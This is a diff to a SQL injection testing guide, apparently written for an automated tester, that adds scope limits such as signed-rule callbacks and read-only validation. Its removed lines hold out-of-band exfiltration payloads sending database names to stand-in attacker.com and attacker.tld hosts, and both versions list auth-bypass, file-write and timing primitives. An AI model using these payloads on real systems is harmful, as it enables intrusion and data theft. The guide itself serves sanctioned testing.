@@ -40,16 +40,19 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 - Use subselect gating to avoid global latency noise
 
 **Out-of-Band (OAST)**
-- DNS/HTTP callbacks via DB-specific primitives
+- DNS/HTTP callbacks via DB-specific primitives, only if the signed rules name a receiver
 
 ## DBMS Primitives
+
+What each database offers. For files, commands and jobs, show that the privilege is there and never use it: see
+Write Primitives.
 
 ### MySQL
 
 - Version/user/db: `@@version`, `database()`, `user()`, `current_user()`
 - Error-based: `extractvalue()`/`updatexml()` (older), JSON functions for error shaping
 - File IO: `LOAD_FILE()`, `SELECT ... INTO DUMPFILE/OUTFILE` (requires FILE privilege, secure_file_priv)
-- OOB/DNS: `LOAD_FILE(CONCAT('\\\\',database(),'.attacker.com\\a'))`
+- OOB/DNS: `LOAD_FILE()` with a UNC path; see Out-of-Band
 - Time: `SLEEP(n)`, `BENCHMARK`
 - JSON: `JSON_EXTRACT`/`JSON_SEARCH` with crafted paths; GIS funcs sometimes leak
 
@@ -95,18 +98,26 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 
 ### Out-of-Band
 
-- Prefer OAST to minimize noise and bypass strict response paths
-- Embed data in DNS labels or HTTP query params
-- MSSQL: `xp_dirtree \\\\<data>.attacker.tld\\a`
-- Oracle: `UTL_HTTP.REQUEST('http://<data>.attacker')`
+- Send a callback only if the signed rules name a receiver, and only to it. Without one use the response, an error or a
+  delay. Never use a public callback service
+- Send a random marker, never data from the database: DNS servers outside the scope would see it
+- MSSQL: `xp_dirtree \\\\<marker>.<receiver>\\a`
+- Oracle: `UTL_HTTP.REQUEST('http://<receiver>/<marker>')`
 - MySQL: `LOAD_FILE` with UNC path
 
 ### Write Primitives
 
-- Auth bypass: inject OR-based tautologies or subselects into login checks
-- Privilege changes: update role/plan/feature flags when UPDATE is injectable
-- File write: `INTO OUTFILE`/`DUMPFILE`, `COPY TO`, `xp_cmdshell` redirection
-- Job/proc abuse: schedule tasks or create procedures/functions when permissions allow
+An injected `UPDATE` or `DELETE` can change every row of a table. Show the flaw without using it:
+
+- Auth bypass: an OR condition only at a sign-in address the signed rules name; if your instructions name none, send none
+- Injectable write: on a record this run created itself, one text field that is stored, `zq7'zq7` against
+  `zq7''zq7`. Never the field that picks the record. No quote at the end of the value, no `AND`, `OR`, comment
+  or second statement. Not on SQL Server, Oracle or a database you do not know
+- One quote fails and two work: a lead. Both fail: not tested, so do not report the field as safe. Both work
+  and both are stored as sent: the field is bound, not injectable
+- Privileges and file access: read them (`current_user`, grants, `secure_file_priv`), never write a file, a
+  role, a job or a procedure. State what the privilege would allow
+- Without a record of the run's own, file a lead that was not tested, with the reason
 
 ### ORM and Query Builders
 
@@ -145,17 +156,17 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 
 1. **Identify query shape** - SELECT/INSERT/UPDATE/DELETE, presence of WHERE/ORDER/GROUP/LIMIT/OFFSET
 2. **Determine input influence** - User input in identifiers vs values
-3. **Confirm injection class** - Reflective errors, boolean diffs, timing, or out-of-band callbacks
+3. **Confirm injection class** - Reflective errors, boolean diffs, or timing
 4. **Choose quietest oracle** - Prefer error-based or boolean over noisy time-based
-5. **Establish extraction channel** - UNION (if visible), error-based, boolean bit extraction, time-based, or OAST/DNS
+5. **Establish extraction channel** - UNION (if visible), error-based, boolean bit extraction, or time-based
 6. **Pivot to metadata** - version, current user, database name
-7. **Target high-value tables** - auth bypass, role changes, filesystem access if feasible
+7. **Read high-value tables** - a few rows; for roles, files and commands, state what the privilege would allow
 
 ## Validation
 
-1. Show a reliable oracle (error/boolean/time/OAST) and prove control by toggling predicates
+1. Show a reliable oracle (error/boolean/time) and prove control by toggling predicates
 2. Extract verifiable metadata (version, current user, database name) using the established channel
-3. Retrieve or modify a non-trivial target (table rows, role flag) within legal scope
+3. Read a non-trivial target (a few table rows, a role flag) within the signed scope, and never modify one
 4. Provide reproducible requests that differ only in the injected fragment
 5. Where applicable, demonstrate defense-in-depth bypass (WAF on, still exploitable via variant)
 
@@ -178,7 +189,7 @@ SQLi remains one of the most durable and impactful vulnerability classes. Modern
 1. Pick the quietest reliable oracle first; avoid noisy long sleeps
 2. Normalize responses (length/ETag/digest) to reduce variance when diffing
 3. Aim for metadata then jump directly to business-critical tables; minimize lateral noise
-4. When UNION fails, switch to error- or blind-based bit extraction; prefer OAST when available
+4. When UNION fails, switch to error- or blind-based bit extraction
 5. Treat ORMs as thin wrappers: raw fragments often slip through; audit `whereRaw`/`orderByRaw`
 6. Use CTEs/derived tables to smuggle expressions when filters block SELECT directly
 7. Exploit JSON/JSONB operators in Postgres and JSON functions in MySQL for side channels
